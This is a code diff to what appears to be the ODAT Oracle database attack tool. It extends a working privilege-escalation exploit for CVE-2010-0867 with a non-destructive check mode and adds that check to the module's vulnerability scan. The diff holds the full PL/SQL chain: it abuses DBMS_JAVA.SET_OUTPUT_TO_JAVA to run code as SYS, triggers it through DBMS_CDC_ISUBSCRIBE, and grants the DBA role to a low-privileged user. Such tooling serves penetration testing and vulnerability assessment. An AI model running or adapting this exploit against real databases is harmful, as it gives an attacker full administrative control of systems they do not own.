@@ -132,44 +132,66 @@ class CVE_XXXX_YYYY (OracleDatabase):
 	# Privilege required: CREATE SESSION only (+ public EXECUTE on DBMS_JAVA and DBMS_CDC_ISUBSCRIBE, default on 11g).
 	# http://www.davidlitchfield.com/HackingAurora.pdf
 	####################################################################################################################
-	def exploit_CVE_2010_0867 (self, user=None):
+	def exploit_CVE_2010_0867 (self, user=None, check=False):
 		'''
-		Try to grant the DBA role to `user` (default: current user) by exploiting CVE-2010-0867.
+		Exploit CVE-2010-0867: run PL/SQL as SYS through DBMS_JAVA.SET_OUTPUT_TO_JAVA.
+		- check=False: grant the DBA role to `user` (default: current user).
+		- check=True : only test the vulnerability with a benign SYS-only read (grants nothing).
 		Returns:
-		- True: the DBA role has been granted (vulnerable)
-		- False: the DBA role has NOT been granted (not vulnerable or error)
-		- None: `user` has the DBA role already (can not tell)
+		- True: DBA role granted (check=False) / vulnerable (check=True)
+		- False: the exploit failed (not vulnerable or error)
+		- None: `user` has the DBA role already (check=False only, can not tell)
 		'''
 		if user == None : user = self.args['user']
 		SINK_ID = "ODAT_CVE_2010_0867"
+		PROBE_MARKER = "ODAT_CVE_2010_0867_OK"
 		# The injected PL/SQL runs as SYS. Single quotes are doubled because it is itself a SQL string literal.
+		if check == True:
+			# Benign proof: a SYS-only read (sys.user$ is unreadable to a low-privileged user) reported
+			# back through the error channel with RAISE_APPLICATION_ERROR. Grants nothing, changes nothing.
+			payload = ("DECLARE PRAGMA AUTONOMOUS_TRANSACTION; n NUMBER; BEGIN "
+				"SELECT COUNT(*) INTO n FROM sys.user$; "
+				"RAISE_APPLICATION_ERROR(-20001, ''{0}:''||n); END;").format(PROBE_MARKER)
+		else:
+			payload = ("DECLARE PRAGMA AUTONOMOUS_TRANSACTION; BEGIN "
+				"EXECUTE IMMEDIATE ''GRANT DBA TO {0}''; COMMIT; END;").format(user)
 		REQ_SET_SINK = ("DECLARE r VARCHAR2(32767); BEGIN r := SYS.DBMS_JAVA.SET_OUTPUT_TO_JAVA("
 			"'{0}','oracle/aurora/rdbms/DbmsJava','SYS','writeOutputToFile','TEXT',"
-			"NULL,NULL,NULL,NULL,0,1,1,1,1,0,"
-			"'DECLARE PRAGMA AUTONOMOUS_TRANSACTION; BEGIN EXECUTE IMMEDIATE ''GRANT DBA TO {1}''; COMMIT; END;',"
-			"NULL); END;")#{0} sink id, {1} user that receives the DBA role
+			"NULL,NULL,NULL,NULL,0,1,1,1,1,0,'{1}',NULL); END;").format(SINK_ID, payload)#{0} sink id, {1} payload run as SYS
 		# Neutralise the sink by overwriting it (same id, ALLOW_REPLACE=1) with an empty initialization statement.
 		REQ_RESET_SINK = ("DECLARE r VARCHAR2(32767); BEGIN r := SYS.DBMS_JAVA.SET_OUTPUT_TO_JAVA("
 			"'{0}','oracle/aurora/rdbms/DbmsJava','SYS','writeOutputToFile','TEXT',"
-			"NULL,NULL,NULL,NULL,0,1,1,1,1,0,NULL,NULL); END;")#{0} sink id
+			"NULL,NULL,NULL,NULL,0,1,1,1,1,0,NULL,NULL); END;").format(SINK_ID)#{0} sink id
 		REQ_TRIGGER = "BEGIN SYS.DBMS_CDC_ISUBSCRIBE.INT_PURGE_WINDOW('ODAT_NO_SUCH_SUB', SYSDATE); END;"
-		logging.info("Try to exploit CVE-2010-0867 to grant the DBA role to {0}".format(user))
-		isDBA = self.hasThisRole('DBA', user)
-		if isDBA == True:
-			logging.info("{0} has the DBA role already. Nothing to do!".format(user))
-			return None
-		elif isDBA == None:
-			logging.info("Impossible to know if {0} is DBA. Cancelling...".format(user))
-			return False
-		logging.info("Installing the Java output sink with the 'GRANT DBA' payload as initialization statement")
-		status = self.__execPLSQL__(REQ_SET_SINK.format(SINK_ID, user))
+		if check == False:
+			logging.info("Try to exploit CVE-2010-0867 to grant the DBA role to {0}".format(user))
+			isDBA = self.hasThisRole('DBA', user)
+			if isDBA == True:
+				logging.info("{0} has the DBA role already. Nothing to do!".format(user))
+				return None
+			elif isDBA == None:
+				logging.info("Impossible to know if {0} is DBA. Cancelling...".format(user))
+				return False
+		else:
+			logging.info("Try to test CVE-2010-0867 with a benign SYS-only read (no privilege is granted)")
+		logging.info("Installing the Java output sink ({0} payload)".format("benign test" if check == True else "'GRANT DBA'"))
+		status = self.__execPLSQL__(REQ_SET_SINK)
 		if isinstance(status, Exception):
 			logging.info("Impossible to install the Java output sink (not vulnerable to CVE-2010-0867): {0}".format(self.cleanError(status)))
 			return False
 		logging.info("Triggering the sink via DBMS_CDC_ISUBSCRIBE.INT_PURGE_WINDOW (an ORA-29548 error is expected here)")
-		self.__execPLSQL__(REQ_TRIGGER)#expected to raise ORA-29548; the payload has already run as SYS by then
+		triggerStatus = self.__execPLSQL__(REQ_TRIGGER)#expected to raise ORA-29548; the payload has already run as SYS by then
 		logging.debug("Trying to neutralise the Java output sink (best effort; the sink is session-scoped anyway)")
-		self.__execPLSQL__(REQ_RESET_SINK.format(SINK_ID))
+		self.__execPLSQL__(REQ_RESET_SINK)
+		if check == True:
+			# Vulnerable iff our benign marker came back through the error channel (proves SYS execution).
+			errText = self.cleanError(triggerStatus) if isinstance(triggerStatus, Exception) else ""
+			if PROBE_MARKER in errText:
+				logging.info("Vulnerable to CVE-2010-0867: the benign payload ran as SYS (marker returned)")
+				return True
+			else:
+				logging.info("Not vulnerable to CVE-2010-0867 (the benign payload did not run as SYS)")
+				return False
 		isDBA = self.hasThisRole('DBA', user)
 		if isDBA == True:
 			logging.info("The DBA role has been granted to {0} with CVE-2010-0867".format(user))
@@ -219,7 +241,17 @@ class CVE_XXXX_YYYY (OracleDatabase):
 		else:
 			logging.info("Impossible to know if this database is vulnerable to this CVE-2018-3004")
 			self.args['print'].unknownNews("Impossible to know")
-		
+		###### CVE-2010-0867 ######
+		self.args['print'].subtitle("Run PL/SQL as SYS via DBMS_JAVA.SET_OUTPUT_TO_JAVA, e.g. to grant DBA (CVE-2010-0867)?")
+		# check=True uses a benign SYS-only read to prove the vulnerability without granting anything.
+		status = self.exploit_CVE_2010_0867(check=True)
+		if status == True:
+			logging.info("The current user can run PL/SQL as SYS and could grant himself the DBA role with CVE-2010-0867")
+			self.args['print'].goodNews("OK")
+		else:
+			logging.info("The current user can not exploit this CVE-2010-0867")
+			self.args['print'].badNews("KO")
+
 def runCVEXXXYYYModule(args):
 	'''
 	Run the CVE_XXXX_YYYY module
